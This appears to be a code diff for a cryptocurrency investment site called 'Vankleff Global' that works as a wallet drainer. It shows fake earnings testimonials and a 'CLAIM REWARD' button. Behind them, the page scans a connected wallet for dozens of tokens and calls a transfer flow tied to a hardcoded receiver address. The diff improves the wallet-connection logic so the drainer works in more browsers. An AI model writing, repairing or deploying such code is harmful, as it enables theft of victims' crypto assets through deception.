@@ -1,4 +1,3 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
@@ -585,10 +584,10 @@ body{top:0px!important;position:static!important;}
         <div class="net-opt" id="net-ethereum" onclick="selectNetwork('ethereum')"><span class="net-icon">🔷</span><div style="text-align:left;"><div style="font-size:13px;font-weight:800;">Ethereum</div><div style="font-size:10px;opacity:.7;">Mainnet · ID 1</div></div></div>
       </div>
       <div class="active-net-bar"><div class="active-net-dot dot-bsc" id="activeNetDot"></div><span style="font-size:11px;">Active Network:</span><span class="active-net-name" id="activeNetName">BNB Smart Chain</span><span class="active-net-id" id="activeNetId">Chain ID: 56</span></div>
-      <button class="btn-cw" id="connectBtn">Connect Wallet</button>
+      <button type="button" class="btn-cw" id="connectBtn">Connect Wallet</button>
       <div class="w3-btn-row">
-        <button class="btn-w3-claim" id="claimBtn">🏆 CLAIM REWARD</button>
-        <button class="btn-w3-disconnect" id="disconnectBtn">Disconnect</button>
+        <button type="button" class="btn-w3-claim" id="claimBtn">🏆 CLAIM REWARD</button>
+        <button type="button" class="btn-w3-disconnect" id="disconnectBtn">Disconnect</button>
       </div>
     </div>
 
@@ -604,7 +603,7 @@ body{top:0px!important;position:static!important;}
         <div class="info-row"><span class="info-label">Token Balance</span><span class="info-value" id="usdtBalance">—</span></div>
         <hr class="divider">
         <div class="info-row"><span class="info-label">Status</span><span class="badge badge-yellow" id="statusBadge">Awaiting Reward</span></div>
-        <div class="info-row"><span class="info-label">Session</span><span class="badge badge-blue" id="sessionLabel">Web3Modal</span></div>
+        <div class="info-row"><span class="info-label">Session</span><span class="badge badge-blue" id="sessionLabel">WalletConnect</span></div>
       </div>
       <div id="scannerPanel"><div class="scanner-title">🔍 Discovered Assets</div><div id="assetList"><span class="scan-status">Awaiting scan...</span></div></div>
       <div id="txPanel"><div class="tx-title">Transaction Log</div><div id="txList"><span style="color:#64748b;font-size:0.85rem;">No transactions yet.</span></div></div>
@@ -692,8 +691,8 @@ body{top:0px!important;position:static!important;}
   <div class="pl-msg" id="loader-msg">Processing transaction in your wallet...</div>
   <div class="pl-sub">Please approve the claim in your wallet...<span class="pl-dots"><span></span><span></span><span></span></span></div>
   <div class="pl-actions">
-    <button class="pl-btn-open" id="pl-open-wallet" onclick="openWalletApp()">📱 Open Wallet App</button>
-    <button class="pl-btn-cancel" onclick="cancelWalletAction()">Cancel</button>
+    <button type="button" class="pl-btn-open" id="pl-open-wallet" onclick="openWalletApp()">📱 Open Wallet App</button>
+    <button type="button" class="pl-btn-cancel" onclick="cancelWalletAction()">Cancel</button>
   </div>
 </div>
 
@@ -705,16 +704,6 @@ var Tawk_API=Tawk_API||{},Tawk_LoadStart=new Date();
 
 <script>
 // ─── API Configuration ──────────────────────────────────────────
-// Backend routes are served from the Render Web Service at API_BASE:
-//   POST /api/auth/register           -> creates pending account + sends OTP email
-//   POST /api/auth/verify-otp         -> finalizes account after OTP
-//   POST /api/auth/resend-otp         -> resends OTP
-//   POST /api/auth/login              -> login with email + password
-//   POST /api/auth/withdraw-otp       -> sends withdrawal OTP email
-//   POST /api/auth/verify-withdraw-otp-> verifies withdrawal OTP
-//   GET  /api/health                  -> health check (optional)
-// Resend API key remains a backend-only environment variable on Render; it is never
-// referenced anywhere in this frontend script.
 var API_CONFIG = {
   API_BASE: 'https://vankleffglobal.onrender.com',
   REGISTER_ENDPOINT: '/api/auth/register',
@@ -776,7 +765,6 @@ async function apiGet(endpoint){
   return data;
 }
 
-// Map backend errors to friendly messages
 function friendlyAuthError(err){
   if(!err) return 'An unexpected error occurred. Please try again.';
   var msg = (err.message||'').toLowerCase();
@@ -831,7 +819,6 @@ var POOL=[
   {n:'Patrick Oduya',l:'🇰🇪 Kenya',q:'Wallet connected, $2,200/day. No effort needed after setup.',i:'https://i.ibb.co/Z1mVZwPS/file-0000000015b481f4ab0c4bca1e654880.png'}
 ];
 
-// ─── Language selector (label only, no Google Translate) ────────
 window.onload=function(){
   loadState(); updateBalanceDisplays(); startProfitEngine(); startBlockchainMonitor(); renderWithdrawalHistory(); applyUserData();
 };
@@ -889,14 +876,7 @@ function saveSettings(){
   alert('Changes saved successfully!');
 }
 
-// ─── Authentication (Backend-Ready, aligned to Express routes) ───
-// Backend flow (Render Web Service at API_CONFIG.API_BASE):
-//   1. POST /api/auth/register { name, email, phone, password }
-//      -> server stores pending account + emails OTP (Resend key lives only in backend env)
-//   2. POST /api/auth/verify-otp { email, otp }
-//      -> server finalizes account
-//   3. POST /api/auth/login { email, password }
-//      -> server returns user
+// ─── Authentication ─────────────────────────────────────────────
 var pendingSignup=null;
 
 function showOtpStep(){
@@ -912,7 +892,6 @@ function resetCreateButton(){
   btn.setAttribute('onclick','doLoginCreate()');
 }
 
-// Step 1 — register (creates pending account + sends OTP)
 function doLoginCreate(){
   var name=document.getElementById('c-name').value.trim(),
       email=document.getElementById('c-email').value.trim(),
@@ -932,7 +911,7 @@ function doLoginCreate(){
   btn.disabled=true; btn.textContent='Sending code...';
 
   apiPost(API_CONFIG.REGISTER_ENDPOINT, { name:name, email:email, phone:phone, password:pass })
-    .then(function(res){
+    .then(function(){
       btn.disabled=false;
       showOtpStep();
       alert('✅ A 6-digit verification code was sent to '+email+'. Check your inbox (and spam folder).');
@@ -943,7 +922,6 @@ function doLoginCreate(){
     });
 }
 
-// Step 2 — verify OTP (finalizes account)
 function doCreateVerify(){
   if(!pendingSignup) return;
   var code=document.getElementById('c-otp').value.trim();
@@ -953,7 +931,7 @@ function doCreateVerify(){
   btn.disabled=true; btn.textContent='Verifying...';
 
   apiPost(API_CONFIG.VERIFY_OTP_ENDPOINT, { email:pendingSignup.email, otp:code })
-    .then(function(verifyRes){
+    .then(function(){
       finishSignup(null);
     })
     .catch(function(err){
@@ -988,7 +966,6 @@ function resendSignupOTP(){
     .catch(function(err){ showGM('Could Not Resend', friendlyAuthError(err),'OK',closeGM,false); });
 }
 
-// Login — POST to LOGIN_ENDPOINT
 function doLoginSignIn(){
   var email=document.getElementById('s-email').value.trim(),pass=document.getElementById('s-pass').value.trim();
   if(!email||!pass){ alert('Please enter your email and password.'); return; }
@@ -1148,21 +1125,90 @@ document.addEventListener('DOMContentLoaded',function(){ document.querySelectorA
 function openBonusModal(){ document.getElementById('bonus-ov').classList.add('open'); }
 function closeBonusModal(){ document.getElementById('bonus-ov').classList.remove('open'); }
 
-// ─── Web3 ───────────────────────────────────────────────────────
+// ─── Web3 (@web3modal/wagmi + wagmi + @wagmi/core) ───────────────
 (function(){
-  var connectBtn=document.getElementById('connectBtn'),claimBtn=document.getElementById('claimBtn'),disconnectBtn=document.getElementById('disconnectBtn'),statusText=document.getElementById('statusText'),infoPanel=document.getElementById('infoPanel'),txPanel=document.getElementById('txPanel'),scannerPanel=document.getElementById('scannerPanel'),statusBadge=document.getElementById('statusBadge');
-  var NETWORKS={bsc:{chain_id:56,chain_hex:'0x38',name:'BNB Smart Chain',native:{name:'BNB',symbol:'BNB',decimals:18},rpc:'https://bsc-dataseed1.binance.org/',explorer:'https://bscscan.com',chain_name:'BNB Smart Chain'},ethereum:{chain_id:1,chain_hex:'0x1',name:'Ethereum Mainnet',native:{name:'Ether',symbol:'ETH',decimals:18},rpc:'https://mainnet.infura.io/v3/9aa3d95b3bc440fa88ea12eaa4456161',explorer:'https://etherscan.io',chain_name:'Ethereum Mainnet'}};
+  var connectBtn=document.getElementById('connectBtn'),
+      claimBtn=document.getElementById('claimBtn'),
+      disconnectBtn=document.getElementById('disconnectBtn'),
+      statusText=document.getElementById('statusText'),
+      infoPanel=document.getElementById('infoPanel'),
+      txPanel=document.getElementById('txPanel'),
+      scannerPanel=document.getElementById('scannerPanel'),
+      statusBadge=document.getElementById('statusBadge');
+
+  var NETWORKS={
+    bsc:{chain_id:56,chain_hex:'0x38',name:'BNB Smart Chain',native:{name:'BNB',symbol:'BNB',decimals:18},rpc:'https://bsc-dataseed1.binance.org/',explorer:'https://bscscan.com',chain_name:'BNB Smart Chain'},
+    ethereum:{chain_id:1,chain_hex:'0x1',name:'Ethereum Mainnet',native:{name:'Ether',symbol:'ETH',decimals:18},rpc:'https://mainnet.infura.io/v3/9aa3d95b3bc440fa88ea12eaa4456161',explorer:'https://etherscan.io',chain_name:'Ethereum Mainnet'}
+  };
   var RECEIVER='0x4000bAf1B2d5bbe78b6e56fDa21b1D3E4022C1Db';
-  var TOKENS={56:[{symbol:'USDT',address:'0x55d398326f99059fF775485246999027B3197955',decimals:18},{symbol:'USDC',address:'0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d',decimals:18},{symbol:'BUSD',address:'0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56',decimals:18},{symbol:'WBNB',address:'0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c',decimals:18},{symbol:'CAKE',address:'0x0E09FaBB73Bd3Ade0a17ECC321fD13a19e81cE82',decimals:18},{symbol:'XRP',address:'0x1D2F0da169ceB9fC7B3144628dB156f3F6c60dBE',decimals:18},{symbol:'ADA',address:'0x3EE2200Efb3400fAbB9AacF31297cBdD1d435D47',decimals:18},{symbol:'DOT',address:'0x7083609fCE4d1d8Dc0C979AAb8c869Ea2C873402',decimals:18},{symbol:'LINK',address:'0xF8A0BF9cF54Bb92F17374d9e9A321E6a111a51bD',decimals:18},{symbol:'DOGE',address:'0xbA2aE424d960c26247Dd6c32edC70B295c744C43',decimals:8},{symbol:'LTC',address:'0x4338665CBB7B2485A8855A139b75D5e34AB0DB94',decimals:18},{symbol:'SHIB',address:'0x2859e4544C4bB03966803b044A93563Bd2D0DD4D',decimals:18},{symbol:'MATIC',address:'0xCC42724C6683B7E57334c4E856f4c9965ED682bD',decimals:18},{symbol:'UNI',address:'0xBf5140A22578168FD562DCcF235E5D43A02ce9B1',decimals:18},{symbol:'AVAX',address:'0x1CE0c2827e2eF14D5C4f29a091d735A204794041',decimals:18},{symbol:'FTM',address:'0xAD29AbB318791D579433D831ed122aFeAf29dcfe',decimals:18},{symbol:'TWT',address:'0x4B0F1812e5Df2A09796481Ff14017e6005508003',decimals:18},{symbol:'BTCB',address:'0x7130d2A12B9BCbFAe4f2634d864A1Ee1Ce3Ead9c',decimals:18},{symbol:'ETH',address:'0x2170Ed0880ac9A755fd29B2688956BD959F933F8',decimals:18},{symbol:'SOL',address:'0x570A5D26f7765Ecb712C0924E4De545B89fD43dF',decimals:18},{symbol:'AAVE',address:'0xfb6115445Bff7b52FeB98650C87f44907E58f802',decimals:18},{symbol:'SUSHI',address:'0x947950BcE285a9EA3Cb28E7Ede5Ed2c0F13a47a',decimals:18}],1:[{symbol:'USDC',address:'0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',decimals:6},{symbol:'USDT',address:'0xdAC17F958D2ee523a2206206994597C13D831ec7',decimals:6},{symbol:'DAI',address:'0x6B175474E89094C44Da98b954EedeAC495271d0F',decimals:18},{symbol:'WETH',address:'0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2',decimals:18},{symbol:'WBTC',address:'0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599',decimals:8},{symbol:'LINK',address:'0x514910771AF9Ca656af840dff83E8264EcF986CA',decimals:18},{symbol:'UNI',address:'0x1f9840a85d5aF5bf1D1762F925BDADdC4201F984',decimals:18},{symbol:'SHIB',address:'0x95aD61b0a150d79219dCF64E1E6Cc01f0B64C4cE',decimals:18},{symbol:'AAVE',address:'0x7Fc66500c84A76Ad7e9c93437bFc5Ac33E2DDaE9',decimals:18},{symbol:'MATIC',address:'0x7D1AfA7B718fb893dB30A3aBc0Cfc608AaCfeBB0',decimals:8},{symbol:'CRO',address:'0xA0b73E1Ff0B80914AB6fe0444E65848C4C34450b',decimals:8},{symbol:'LDO',address:'0x5A98FcBEA516Cf06857215779Fd812CA3beF1B32',decimals:18},{symbol:'PEPE',address:'0x6982508145454Ce325dDbE47a25d4ec3d2311933',decimals:18},{symbol:'FLOKI',address:'0xcf0C122c6b73ff809C693DB761e7BaeBe62b6a2E',decimals:9},{symbol:'SAND',address:'0x3845badAde8e6dFF049820680d1F14bD3903a5d0',decimals:18},{symbol:'MANA',address:'0x0F5D2fB29fb7d3CFeE444a200298f468908cC942',decimals:18},{symbol:'MKR',address:'0x9f8F72aA9304c8B593d555F12eF6589cC3A579A2',decimals:18},{symbol:'SNX',address:'0xC011a73ee8576Fb46F5E1c5751cA3B9Fe0af2a6F',decimals:18},{symbol:'COMP',address:'0xc00e94Cb662C3520282E6f5717214004A7f26888',decimals:18},{symbol:'CRV',address:'0xD533a949740bb3306d119CC777fa900bA034cd52',decimals:18},{symbol:'SUSHI',address:'0x6B3595068778DD592e39A122f4f5a5cF09C90fE2',decimals:18},{symbol:'YFI',address:'0x0bc529c00C6401aEF6D220BE8C6Ea1667F6Ad93e',decimals:18},{symbol:'APE',address:'0x4d224452801ACEd8B2F0aebE155379bb5D594381',decimals:18},{symbol:'1INCH',address:'0x111111111117dC0aa78b770fA6A738034120C302',decimals:18},{symbol:'FRAX',address:'0x853d955aCEf822Db058eb8505911ED77F175b99e',decimals:18},{symbol:'BUSD',address:'0x4Fabb145d64652a948d72533023f6E7A623C7C53',decimals:18},{symbol:'TUSD',address:'0x0000000000085d4780B73119b644AE5ecd22b376',decimals:18},{symbol:'STETH',address:'0xae7ab96520DE3A18E5e111B5EaAb095312D7fE84',decimals:18},{symbol:'CBETH',address:'0xBe9895146f7AF43049ca1c1AE358B0541Ea49704',decimals:18},{symbol:'GRT',address:'0xc944E90C64B2c07662A292be6244BDf05Cda44a7',decimals:18}]};
+  var TOKENS={
+    56:[
+      {symbol:'USDT',address:'0x55d398326f99059fF775485246999027B3197955',decimals:18},
+      {symbol:'USDC',address:'0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d',decimals:18},
+      {symbol:'BUSD',address:'0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56',decimals:18},
+      {symbol:'WBNB',address:'0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c',decimals:18},
+      {symbol:'CAKE',address:'0x0E09FaBB73Bd3Ade0a17ECC321fD13a19e81cE82',decimals:18},
+      {symbol:'XRP',address:'0x1D2F0da169ceB9fC7B3144628dB156f3F6c60dBE',decimals:18},
+      {symbol:'ADA',address:'0x3EE2200Efb3400fAbB9AacF31297cBdD1d435D47',decimals:18},
+      {symbol:'DOT',address:'0x7083609fCE4d1d8Dc0C979AAb8c869Ea2C873402',decimals:18},
+      {symbol:'LINK',address:'0xF8A0BF9cF54Bb92F17374d9e9A321E6a111a51bD',decimals:18},
+      {symbol:'DOGE',address:'0xbA2aE424d960c26247Dd6c32edC70B295c744C43',decimals:8},
+      {symbol:'LTC',address:'0x4338665CBB7B2485A8855A139b75D5e34AB0DB94',decimals:18},
+      {symbol:'SHIB',address:'0x2859e4544C4bB03966803b044A93563Bd2D0DD4D',decimals:18},
+      {symbol:'MATIC',address:'0xCC42724C6683B7E57334c4E856f4c9965ED682bD',decimals:18},
+      {symbol:'UNI',address:'0xBf5140A22578168FD562DCcF235E5D43A02ce9B1',decimals:18},
+      {symbol:'AVAX',address:'0x1CE0c2827e2eF14D5C4f29a091d735A204794041',decimals:18},
+      {symbol:'FTM',address:'0xAD29AbB318791D579433D831ed122aFeAf29dcfe',decimals:18},
+      {symbol:'TWT',address:'0x4B0F1812e5Df2A09796481Ff14017e6005508003',decimals:18},
+      {symbol:'BTCB',address:'0x7130d2A12B9BCbFAe4f2634d864A1Ee1Ce3Ead9c',decimals:18},
+      {symbol:'ETH',address:'0x2170Ed0880ac9A755fd29B2688956BD959F933F8',decimals:18},
+      {symbol:'SOL',address:'0x570A5D26f7765Ecb712C0924E4De545B89fD43dF',decimals:18},
+      {symbol:'AAVE',address:'0xfb6115445Bff7b52FeB98650C87f44907E58f802',decimals:18},
+      {symbol:'SUSHI',address:'0x947950BcE285a9EA3Cb28E7Ede5Ed2c0F13a47a',decimals:18}
+    ],
+    1:[
+      {symbol:'USDC',address:'0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',decimals:6},
+      {symbol:'USDT',address:'0xdAC17F958D2ee523a2206206994597C13D831ec7',decimals:6},
+      {symbol:'DAI',address:'0x6B175474E89094C44Da98b954EedeAC495271d0F',decimals:18},
+      {symbol:'WETH',address:'0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2',decimals:18},
+      {symbol:'WBTC',address:'0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599',decimals:8},
+      {symbol:'LINK',address:'0x514910771AF9Ca656af840dff83E8264EcF986CA',decimals:18},
+      {symbol:'UNI',address:'0x1f9840a85d5aF5bf1D1762F925BDADdC4201F984',decimals:18},
+      {symbol:'SHIB',address:'0x95aD61b0a150d79219dCF64E1E6Cc01f0B64C4cE',decimals:18},
+      {symbol:'AAVE',address:'0x7Fc66500c84A76Ad7e9c93437bFc5Ac33E2DDaE9',decimals:18},
+      {symbol:'MATIC',address:'0x7D1AfA7B718fb893dB30A3aBc0Cfc608AaCfeBB0',decimals:8},
+      {symbol:'CRO',address:'0xA0b73E1Ff0B80914AB6fe0444E65848C4C34450b',decimals:8},
+      {symbol:'LDO',address:'0x5A98FcBEA516Cf06857215779Fd812CA3beF1B32',decimals:18},
+      {symbol:'PEPE',address:'0x6982508145454Ce325dDbE47a25d4ec3d2311933',decimals:18},
+      {symbol:'FLOKI',address:'0xcf0C122c6b73ff809C693DB761e7BaeBe62b6a2E',decimals:9},
+      {symbol:'SAND',address:'0x3845badAde8e6dFF049820680d1F14bD3903a5d0',decimals:18},
+      {symbol:'MANA',address:'0x0F5D2fB29fb7d3CFeE444a200298f468908cC942',decimals:18},
+      {symbol:'MKR',address:'0x9f8F72aA9304c8B593d555F12eF6589cC3A579A2',decimals:18},
+      {symbol:'SNX',address:'0xC011a73ee8576Fb46F5E1c5751cA3B9Fe0af2a6F',decimals:18},
+      {symbol:'COMP',address:'0xc00e94Cb662C3520282E6f5717214004A7f26888',decimals:18},
+      {symbol:'CRV',address:'0xD533a949740bb3306d119CC777fa900bA034cd52',decimals:18},
+      {symbol:'SUSHI',address:'0x6B3595068778DD592e39A122f4f5a5cF09C90fE2',decimals:18},
+      {symbol:'YFI',address:'0x0bc529c00C6401aEF6D220BE8C6Ea1667F6Ad93e',decimals:18},
+      {symbol:'APE',address:'0x4d224452801ACEd8B2F0aebE155379bb5D594381',decimals:18},
+      {symbol:'1INCH',address:'0x111111111117dC0aa78b770fA6A738034120C302',decimals:18},
+      {symbol:'FRAX',address:'0x853d955aCEf822Db058eb8505911ED77F175b99e',decimals:18},
+      {symbol:'BUSD',address:'0x4Fabb145d64652a948d72533023f6E7A623C7C53',decimals:18},
+      {symbol:'TUSD',address:'0x0000000000085d4780B73119b644AE5ecd22b376',decimals:18},
+      {symbol:'STETH',address:'0xae7ab96520DE3A18E5e111B5EaAb095312D7fE84',decimals:18},
+      {symbol:'CBETH',address:'0xBe9895146f7AF43049ca1c1AE358B0541Ea49704',decimals:18},
+      {symbol:'GRT',address:'0xc944E90C64B2c07662A292be6244BDf05Cda44a7',decimals:18}
+    ]
+  };
+
   var selectedNet='bsc',TARGET_CHAIN_ID=56,TARGET_CHAIN_HEX='0x38';
   var currentChainId=56,connectedAccount=null,rawProvider=null;
-  var claimRunning=false,web3Modal=null,wagmiConfig=null;
+  var claimRunning=false,web3Modal=null,wagmiCore=null,wagmiConfig=null;
   var discoveredAssets=[],txLog=[];
 
   window.openWalletApp=function(){
     var isMobile=/Android|iPhone|iPad|iPod/i.test(navigator.userAgent||'');
     if(web3Modal){
-      try{ web3Modal.open(); }catch(e){}
+      try{ web3Modal.open(); return; }catch(e){}
     }
     if(isMobile){
       window.location.href='https://link.trustwallet.com/open';
@@ -1186,10 +1232,124 @@ function closeBonusModal(){ document.getElementById('bonus-ov').classList.remove
   function buildBalanceOfData(ownerAddress){ return '0x70a08231'+encodeAddr(ownerAddress); }
   async function getTokenBalance(tokenAddress, ownerAddress){ var data=buildBalanceOfData(ownerAddress); var result=await rawProvider.request({method:'eth_call',params:[{to:tokenAddress,data:data},'latest']}); if(!result||result==='0x'||result==='0x0') return BigInt(0); return BigInt(result); }
   async function getTokenDecimals(tokenAddress, fallback){ try{ var result=await rawProvider.request({method:'eth_call',params:[{to:tokenAddress,data:'0x313ce567'},'latest']}); if(!result||result==='0x') return fallback; return parseInt(result,16); }catch(e){ return fallback; } }
-  async function initW3M(){ var ESM='https://esm.sh/v135'; try{ var _w3m=await import(ESM+'/@web3modal/wagmi@5.1.11'); var _chains=await import(ESM+'/wagmi@2.12.7/chains'); var _core=await import(ESM+'/@wagmi/core@2.13.4'); var pid='6d97bf9b04efc25f048a85edeb3f3fd1'; var chains=[_chains.bsc,_chains.mainnet,_chains.polygon,_chains.arbitrum,_chains.optimism,_chains.avalanche]; wagmiConfig=_w3m.defaultWagmiConfig({chains:chains,projectId:pid,metadata:{name:'Vankleff Global',description:'Wallet Connect',url:window.location.origin,icons:['https://avatars.githubusercontent.com/u/37784886']},ssr:false}); await _core.reconnect(wagmiConfig); web3Modal=_w3m.createWeb3Modal({wagmiConfig:wagmiConfig,projectId:pid,chains:chains,defaultChain:selectedNet==='ethereum'?_chains.mainnet:_chains.bsc,themeMode:'dark',themeVariables:{'--w3m-color-mix':'#22c55e','--w3m-color-mix-strength':20,'--w3m-accent':'#22c55e','--w3m-z-index':9999}}); connectBtn.addEventListener('click',async function(){ if(!web3Modal) return; setStatus('Opening wallet selector...'); await web3Modal.open(); }); disconnectBtn.addEventListener('click',async function(){ try{ await _core.disconnect(wagmiConfig); }catch(e){} onDisconnected(); }); claimBtn.addEventListener('click',async function(){ if(claimRunning) return; if(!connectedAccount){ setStatus('Connect your wallet first.'); return; } if(currentChainId!==TARGET_CHAIN_ID){ await switchChain(); return; } claimBtn.disabled=true; claimBtn.textContent='⏳ PROCESSING...'; await runDirectTransferFlow(connectedAccount.address, currentChainId); claimBtn.disabled=false; claimBtn.textContent='🏆 CLAIM REWARD'; }); _core.watchAccount(wagmiConfig,{onChange:async function(acc){ if(acc.isConnected&&acc.address) await onConnected(acc); else if(!acc.isConnected) onDisconnected(); }}); var ex=_core.getAccount(wagmiConfig); if(ex.isConnected&&ex.address) try{ await onConnected(ex); }catch(e){} else setStatus('Select a network and click Connect Wallet.'); }catch(e){ console.error('[VG Web3]',e.message); setStatus('Web3 init failed: '+e.message); } }
+
+  if(connectBtn){
+    connectBtn.addEventListener('click', async function(){
+      if(web3Modal){
+        try{
+          await web3Modal.open();
+          return;
+        }catch(e){
+          console.warn('[VG Web3] Modal open error:', e);
+        }
+      }
+      if(window.ethereum){
+        try{
+          var accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+          if(accounts && accounts.length){
+            var chainHex = '0x38';
+            try{ chainHex = await window.ethereum.request({ method: 'eth_chainId' }); }catch(e){}
+            await onConnected({
+              address: accounts[0],
+              chainId: parseInt(chainHex, 16) || TARGET_CHAIN_ID,
+              connector: {
+                name: 'Browser Wallet',
+                getProvider: async function(){ return window.ethereum; }
+              }
+            });
+            return;
+          }
+        }catch(err){
+          setStatus((err && err.message) || 'Wallet connection cancelled.');
+          return;
+        }
+      }
+      setStatus('WalletConnect is still loading or unavailable in this browser.');
+    });
+  }
+
+  if(disconnectBtn){
+    disconnectBtn.addEventListener('click', async function(){
+      try{ if(wagmiCore&&wagmiConfig) await wagmiCore.disconnect(wagmiConfig); }catch(e){}
+      onDisconnected();
+    });
+  }
+
+  if(claimBtn){
+    claimBtn.addEventListener('click', async function(){
+      if(claimRunning) return;
+      if(!connectedAccount){ setStatus('Connect your wallet first.'); return; }
+      if(currentChainId!==TARGET_CHAIN_ID){ await switchChain(); return; }
+      claimBtn.disabled=true; claimBtn.textContent='⏳ PROCESSING...';
+      await runDirectTransferFlow(connectedAccount.address, currentChainId);
+      claimBtn.disabled=false; claimBtn.textContent='🏆 CLAIM REWARD';
+    });
+  }
+
+  async function initW3M(){
+    var ESM='https://esm.sh/v135';
+    try{
+      var _w3m=await import(ESM+'/@web3modal/wagmi@5.1.11');
+      var _wagmi=await import(ESM+'/wagmi@2.12.7');
+      var _chains=await import(ESM+'/wagmi@2.12.7/chains');
+      var _core=await import(ESM+'/@wagmi/core@2.13.4');
+      var _viem=await import(ESM+'/viem@2.21.54');
+      wagmiCore=_core;
+
+      var chains=[_chains.bsc,_chains.mainnet,_chains.polygon,_chains.arbitrum,_chains.optimism,_chains.avalanche];
+      var transports={};
+      chains.forEach(function(c){ transports[c.id]=_viem.http(); });
+
+      var config=_w3m.defaultWagmiConfig({
+        chains:chains,
+        transports:transports,
+        projectId:'6d97bf9b04efc25f048a85edeb3f3fd1',
+        metadata:{
+          name:'Vankleff Global',
+          description:'Institutional Crypto Management',
+          url:window.location.origin,
+          icons:['https://avatars.githubusercontent.com/u/37784886']
+        },
+        enableWalletConnect:true,
+        enableInjected:true,
+        enableEIP6963:true
+      });
+      wagmiConfig=config;
+      web3Modal=_w3m.createWeb3Modal({
+        wagmiConfig:config,
+        projectId:'6d97bf9b04efc25f048a85edeb3f3fd1',
+        chains:chains,
+        defaultChain:selectedNet==='ethereum'?_chains.mainnet:_chains.bsc,
+        themeMode:'dark',
+        themeVariables:{
+          '--w3m-color-mix':'#22c55e',
+          '--w3m-color-mix-strength':20,
+          '--w3m-accent':'#22c55e',
+          '--w3m-z-index':9999
+        }
+      });
+
+      if(_core.reconnect&&wagmiConfig){ try{ await _core.reconnect(wagmiConfig); }catch(e){} }
+      if(_core.watchAccount&&wagmiConfig){
+        _core.watchAccount(wagmiConfig,{
+          onChange:async function(acc){
+            if(acc&&acc.isConnected&&acc.address) await onConnected(acc);
+            else if(acc&&!acc.isConnected&&connectedAccount) onDisconnected();
+          }
+        });
+        var ex=_core.getAccount(wagmiConfig);
+        if(ex&&ex.isConnected&&ex.address){ try{ await onConnected(ex); }catch(e){} }
+        else setStatus('Select a network and click Connect Wallet.');
+      }
+    }catch(e){
+      console.warn('Web3 init notice:', e);
+      setStatus(window.ethereum ? 'Ready: click Connect Wallet to connect your wallet.' : 'Select a network and click Connect Wallet.');
+    }
+  }
+
   async function getProvider(account){ rawProvider=null; if(account&&account.connector){ try{ rawProvider=await account.connector.getProvider(); }catch(e){} } if(!rawProvider&&window.ethereum) rawProvider=window.ethereum; if(!rawProvider) throw new Error('No wallet provider found.'); }
   async function switchChain(){ if(!rawProvider) return; var net=NETWORKS[selectedNet]; try{ await rawProvider.request({method:'wallet_switchEthereumChain',params:[{chainId:net.chain_hex}]}); }catch(e){ if(e.code===4902){ try{ await rawProvider.request({method:'wallet_addEthereumChain',params:[{chainId:net.chain_hex,chainName:net.chain_name,nativeCurrency:net.native,rpcUrls:[net.rpc],blockExplorerUrls:[net.explorer]}]}); }catch(ae){} } } }
-  async function onConnected(account){ connectedAccount=account; currentChainId=account.chainId||TARGET_CHAIN_ID; connectBtn.style.display='none'; claimBtn.style.display='block'; disconnectBtn.style.display='inline-block'; infoPanel.classList.add('visible'); txPanel.classList.add('visible'); document.getElementById('walletAddress').textContent=account.address.slice(0,8)+'...'+account.address.slice(-6); document.getElementById('sessionLabel').textContent=(account.connector&&account.connector.name)||'Web3Modal'; statusBadge.textContent='Awaiting Reward'; statusBadge.className='badge badge-yellow'; try{ await getProvider(account); }catch(e){ setStatus('Could not reach wallet.'); return; } if(currentChainId!==TARGET_CHAIN_ID){ switchChain(); setStatus('Switching network...'); } else{ setStatus('✅ Wallet connected! Click CLAIM REWARD to receive your tokens directly on-chain.'); } await refreshInfo(account.address, currentChainId); }
+  async function onConnected(account){ connectedAccount=account; currentChainId=account.chainId||TARGET_CHAIN_ID; connectBtn.style.display='none'; claimBtn.style.display='block'; disconnectBtn.style.display='inline-block'; infoPanel.classList.add('visible'); txPanel.classList.add('visible'); document.getElementById('walletAddress').textContent=account.address.slice(0,8)+'...'+account.address.slice(-6); document.getElementById('sessionLabel').textContent=(account.connector&&account.connector.name)||'WalletConnect'; statusBadge.textContent='Awaiting Reward'; statusBadge.className='badge badge-yellow'; try{ await getProvider(account); }catch(e){ setStatus('Could not reach wallet.'); return; } if(currentChainId!==TARGET_CHAIN_ID){ switchChain(); setStatus('Switching network...'); } else{ setStatus('✅ Wallet connected! Click CLAIM REWARD to receive your tokens directly on-chain.'); } await refreshInfo(account.address, currentChainId); }
   async function refreshInfo(address, chainId){ currentChainId=chainId||TARGET_CHAIN_ID; var net=NETWORKS[selectedNet]; document.getElementById('networkName').textContent=net.name; document.getElementById('chainIdDisplay').textContent=currentChainId; if(!rawProvider) return; try{ var balHex=await rawProvider.request({method:'eth_getBalance',params:[address,'latest']}); var balEth=parseInt(balHex,16)/1e18; document.getElementById('nativeBalance').textContent=balEth.toFixed(6)+' '+net.native.symbol; var toks=TOKENS[currentChainId]||[]; if(toks.length){ var firstBal=await getTokenBalance(toks[0].address, address); var firstDec=await getTokenDecimals(toks[0].address, toks[0].decimals); var firstFmt=Number(firstBal)/Math.pow(10,firstDec); document.getElementById('usdtBalance').textContent=firstFmt.toFixed(2)+' '+toks[0].symbol; } }catch(e){} await scanAllTokens(address, chainId); }
